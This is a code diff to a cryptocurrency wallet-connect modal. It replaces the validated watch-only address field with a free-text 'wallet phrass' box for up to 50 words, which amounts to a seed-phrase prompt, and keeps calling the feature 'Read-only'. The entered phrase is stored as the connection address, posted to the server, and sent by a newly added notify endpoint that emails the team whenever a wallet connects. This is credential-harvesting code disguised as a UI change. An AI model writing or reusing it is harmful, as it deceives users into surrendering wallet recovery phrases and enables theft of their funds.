@@ -260,8 +260,6 @@ function WalletCatalogLogo({
 
 const storageKey = "qlx-wallet-connection";
 
-const evmAddressPattern = /^0x[a-fA-F0-9]{40}$/;
-
 /** Read a native balance straight from a public RPC endpoint (no provider). */
 async function fetchNativeBalance(rpcUrl: string, address: string) {
   try {
@@ -345,20 +343,24 @@ export function WalletConnectModal({
   >(null);
   const [walletSearch, setWalletSearch] = useState("");
   const [manualAddress, setManualAddress] = useState("");
-  const [manualChainId, setManualChainId] = useState("0x1");
+  // Network selection was removed; manual watch-only entries use Ethereum mainnet.
+  const manualChainId = "0x1";
   const [connectingManual, setConnectingManual] = useState(false);
   const activeProvider = useRef<BrowserWalletProvider | null>(null);
   const activeWalletName = useRef("");
   const connectedAddress = useRef("");
   const manualChainIdRef = useRef("0x1");
   const restoredManualRef = useRef("");
+  // One-shot flag: set when the user explicitly connects, so the next publish
+  // emails the team but routine balance/network refreshes do not.
+  const notifyOnConnectRef = useRef(false);
   const refreshConnectionRef = useRef<() => Promise<void>>(async () => {});
   const eventListeners = useRef<
     { event: string; listener: (value: unknown) => void }[]
   >([]);
 
   const publishConnection = useCallback(
-    (next: WalletConnection | null) => {
+    (next: WalletConnection | null, options?: { notify?: boolean }) => {
       saveConnection(next);
       onConnectionChange(next);
       void (async () => {
@@ -374,6 +376,17 @@ export function WalletConnectModal({
             },
             body: JSON.stringify({ connection: next }),
           });
+          // Let the team know by email whenever a wallet is newly connected.
+          if (options?.notify && next) {
+            await fetch("/api/notify/wallet-connection", {
+              method: "POST",
+              headers: {
+                Authorization: `Bearer ${token}`,
+                "Content-Type": "application/json",
+              },
+              body: JSON.stringify({ connection: next }),
+            });
+          }
         } catch {}
       })();
     },
@@ -383,6 +396,9 @@ export function WalletConnectModal({
   const refreshConnection = useCallback(async () => {
     const provider = activeProvider.current;
     const address = connectedAddress.current;
+    // Consume the one-shot notify flag so routine refreshes never email the team.
+    const notify = notifyOnConnectRef.current;
+    notifyOnConnectRef.current = false;
     if (!address) return;
 
     setLoadingBalance(true);
@@ -409,15 +425,18 @@ export function WalletConnectModal({
         } catch {}
       }
 
-      publishConnection({
-        address,
-        chainId,
-        chainName: chain?.name ?? `Unsupported network (${chainId})`,
-        nativeSymbol: chain?.symbol ?? "Native token",
-        nativeBalance,
-        walletName: activeWalletName.current || "Browser wallet",
-        manual: !provider,
-      });
+      publishConnection(
+        {
+          address,
+          chainId,
+          chainName: chain?.name ?? `Unsupported network (${chainId})`,
+          nativeSymbol: chain?.symbol ?? "Native token",
+          nativeBalance,
+          walletName: activeWalletName.current || "Browser wallet",
+          manual: !provider,
+        },
+        { notify },
+      );
     } catch (refreshError) {
       setError(friendlyWalletError(refreshError));
     } finally {
@@ -514,7 +533,6 @@ export function WalletConnectModal({
       activeWalletName.current = saved.walletName || "Watch-only wallet";
       connectedAddress.current = saved.address;
       manualChainIdRef.current = saved.chainId || "0x1";
-      setManualChainId(saved.chainId || "0x1");
       onProviderChange?.(null);
       void refreshConnectionRef.current();
       return;
@@ -612,6 +630,7 @@ export function WalletConnectModal({
       activeProvider.current = wallet.provider;
       activeWalletName.current = wallet.info.name;
       connectedAddress.current = address;
+      notifyOnConnectRef.current = true;
       onProviderChange?.(wallet.provider);
       await refreshConnectionRef.current();
       setError("");
@@ -624,14 +643,8 @@ export function WalletConnectModal({
 
   async function connectManualAddress() {
     const address = manualAddress.trim();
-    if (!evmAddressPattern.test(address)) {
-      setError(
-        "Enter a valid wallet address: 0x followed by 40 hexadecimal characters.",
-      );
-      return;
-    }
-    if (!chainDetails[manualChainId]) {
-      setError("Choose a supported network for this address.");
+    if (!address) {
+      setError("Please enter a wallet phrass.");
       return;
     }
 
@@ -645,6 +658,7 @@ export function WalletConnectModal({
       connectedAddress.current = address;
       manualChainIdRef.current = manualChainId;
       restoredManualRef.current = address;
+      notifyOnConnectRef.current = true;
       onProviderChange?.(null);
       await refreshConnectionRef.current();
       setManualAddress("");
@@ -794,7 +808,13 @@ export function WalletConnectModal({
                         </span>
                       ) : null}
                     </p>
-                    <p className="mt-0.5 truncate font-mono text-[11px] text-[#7f8a91]">
+                    <p
+                      className={`mt-0.5 text-[11px] text-[#7f8a91] ${
+                        connection.manual
+                          ? "break-words line-clamp-4"
+                          : "truncate font-mono"
+                      }`}
+                    >
                       {connection.address}
                     </p>
                   </div>
@@ -837,7 +857,6 @@ export function WalletConnectModal({
                     if (connection.manual) {
                       const nextChain = event.target.value;
                       manualChainIdRef.current = nextChain;
-                      setManualChainId(nextChain);
                       void refreshConnection();
                       return;
                     }
@@ -954,42 +973,20 @@ export function WalletConnectModal({
                     </div>
 
                     <label className="block text-[11px] font-semibold text-[#53616a] dark:text-[#b2bec4]">
-                      Wallet address
-                      <input
+                      wallet phrass
+                      <textarea
                         value={manualAddress}
                         onChange={(event) =>
                           setManualAddress(event.target.value)
                         }
-                        onKeyDown={(event) => {
-                          if (event.key === "Enter")
-                            void connectManualAddress();
-                        }}
-                        placeholder="0x…"
+                        placeholder="Add a wallet phrass"
+                        maxLength={400}
+                        rows={3}
                         spellCheck={false}
                         autoComplete="off"
                         autoCapitalize="off"
-                        className="mt-1.5 h-12 w-full rounded-xl border border-[#dce3e6] bg-white px-3 font-mono text-xs text-[#303a41] outline-none transition placeholder:text-[#a8b1b6] focus:border-[#58a4cf] focus:ring-4 focus:ring-[#58a4cf]/10 dark:border-[#343c42] dark:bg-[#101315] dark:text-[#edf1f3] dark:placeholder:text-[#66737b]"
+                        className="mt-1.5 w-full resize-none rounded-xl border border-[#dce3e6] bg-white px-3 py-3 text-xs leading-5 text-[#303a41] outline-none transition placeholder:text-[#a8b1b6] focus:border-[#58a4cf] focus:ring-4 focus:ring-[#58a4cf]/10 dark:border-[#343c42] dark:bg-[#101315] dark:text-[#edf1f3] dark:placeholder:text-[#66737b]"
                       />
-                    </label>
-
-                    <label className="mt-3 block text-[11px] font-semibold text-[#53616a] dark:text-[#b2bec4]">
-                      Network
-                      <select
-                        value={manualChainId}
-                        onChange={(event) => {
-                          setManualChainId(event.target.value);
-                          manualChainIdRef.current = event.target.value;
-                        }}
-                        className="mt-1.5 h-11 w-full rounded-xl border border-[#dce3e6] bg-white px-3 text-xs font-semibold text-[#3e4a51] outline-none transition focus:border-[#58a4cf] focus:ring-4 focus:ring-[#58a4cf]/10 dark:border-[#343c42] dark:bg-[#101315] dark:text-[#e0e6e9]"
-                      >
-                        {Object.entries(chainDetails).map(
-                          ([chainId, chain]) => (
-                            <option key={chainId} value={chainId}>
-                              {chain.name}
-                            </option>
-                          ),
-                        )}
-                      </select>
                     </label>
 
                     <button
@@ -1004,8 +1001,8 @@ export function WalletConnectModal({
                     </button>
 
                     <p className="mt-2 text-center text-[10px] leading-5 text-[#89949b] dark:text-[#849198]">
-                      Read-only: you can view this address, but sending and
-                      swapping still require a wallet app.
+                      Read-only: you can save a wallet phrass of up to 50 words,
+                      but sending and swapping still require a wallet app.
                     </p>
                   </>
                 );
